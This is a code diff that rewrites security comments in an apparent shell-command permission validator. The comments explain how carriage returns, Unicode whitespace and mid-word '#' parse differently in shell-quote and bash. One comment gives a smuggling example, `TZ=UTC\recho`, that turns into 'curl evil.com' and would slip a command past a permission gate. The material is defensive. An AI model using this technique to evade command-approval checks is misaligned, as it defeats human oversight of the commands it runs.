@@ -49,8 +49,8 @@ export function validateNewlines(context: ValidationContext): PermissionResult {
  * SECURITY: Carriage return (\r, 0x0D) IS a misparsing concern, unlike LF.
  *
  * Parser differential:
- *   - shell-quote's BAREWORD regex uses `[^\s...]` — JS `\s` INCLUDES \r, so
- *     shell-quote treats CR as a token boundary. `TZ=UTC\recho` tokenizes as
+ *   - shell-quote lists \r among the blanks that end a word, so CR is a token
+ *     boundary to it. `TZ=UTC\recho` tokenizes as
  *     TWO tokens: ['TZ=UTC', 'echo']. splitCommand joins with space →
  *     'TZ=UTC echo curl evil.com'.
  *   - bash's default IFS = $' \t\n' — CR is NOT in IFS. bash sees
@@ -68,8 +68,8 @@ export function validateNewlines(context: ValidationContext): PermissionResult {
  * and blocks at the bashPermissions gate.
  *
  * Checks originalCommand (not fullyUnquotedPreStrip) because CR inside single
- * quotes is ALSO a misparsing concern for the same reason: shell-quote's `\s`
- * still tokenizes it, but bash treats it as literal. Block ALL unquoted-or-SQ CR.
+ * quotes is ALSO a misparsing concern for the same reason: shell-quote still
+ * tokenizes it, but bash treats it as literal. Block ALL unquoted-or-SQ CR.
  * Only exception: CR inside DOUBLE quotes where bash also treats it as data
  * and shell-quote preserves the token (no split).
  */
@@ -115,10 +115,9 @@ export function validateCarriageReturn(context: ValidationContext): PermissionRe
   return { behavior: 'passthrough', message: 'CR only inside double quotes' }
 }
 
-// Matches Unicode whitespace characters that shell-quote treats as word
-// separators but bash treats as literal word content. While this differential
-// is defense-favorable (shell-quote over-splits), blocking these proactively
-// prevents future edge cases.
+// Matches Unicode whitespace characters, which are literal word content to
+// bash. shell-quote reads them that way too since 1.12.1, but the `\s` of the
+// checks in this codebase still takes them for blanks.
 // eslint-disable-next-line no-misleading-character-class
 export const UNICODE_WS_RE =
   /[\u00A0\u1680\u2000-\u200A\u2028\u2029\u202F\u205F\u3000\uFEFF]/
@@ -140,8 +139,9 @@ export function validateUnicodeWhitespace(
 export function validateMidWordHash(context: ValidationContext): PermissionResult {
   const { unquotedKeepQuoteChars } = context
   // Match # preceded by a non-whitespace character (mid-word hash).
-  // shell-quote treats mid-word # as comment-start but bash treats it as a
-  // literal character, creating a parser differential.
+  // It is a literal character to bash, and until 1.12.1 it started a comment
+  // to shell-quote, which hid the rest of the command. They agree now; ceasing
+  // to ask is a decision of its own, not part of a version bump.
   //
   // Uses unquotedKeepQuoteChars (which preserves quote delimiters but strips
   // quoted content) to catch quote-adjacent # like 'x'# — fullyUnquotedPreStrip
@@ -150,12 +150,8 @@ export function validateMidWordHash(context: ValidationContext): PermissionResul
   // SECURITY: Also check the CONTINUATION-JOINED version. The context is built
   // from the original command (pre-continuation-join). For `foo\<NL>#bar`,
   // pre-join the `#` is preceded by `\n` (whitespace → `/\S#/` doesn't match),
-  // but post-join it's preceded by `o` (non-whitespace → matches). shell-quote
-  // operates on the post-join text (line continuations are joined in
-  // splitCommand), so the parser differential manifests on the joined text.
-  // While not directly exploitable (the `#...` fragment still prompts as its
-  // own subcommand), this is a defense-in-depth gap — shell-quote would drop
-  // post-`#` content from path extraction.
+  // but post-join it's preceded by `o` (non-whitespace → matches), and the
+  // joined text is the one splitCommand hands to shell-quote.
   //
   // Exclude ${# which is bash string-length syntax (e.g., ${#var}).
   // Note: the lookbehind must be placed immediately before # (not before \S)
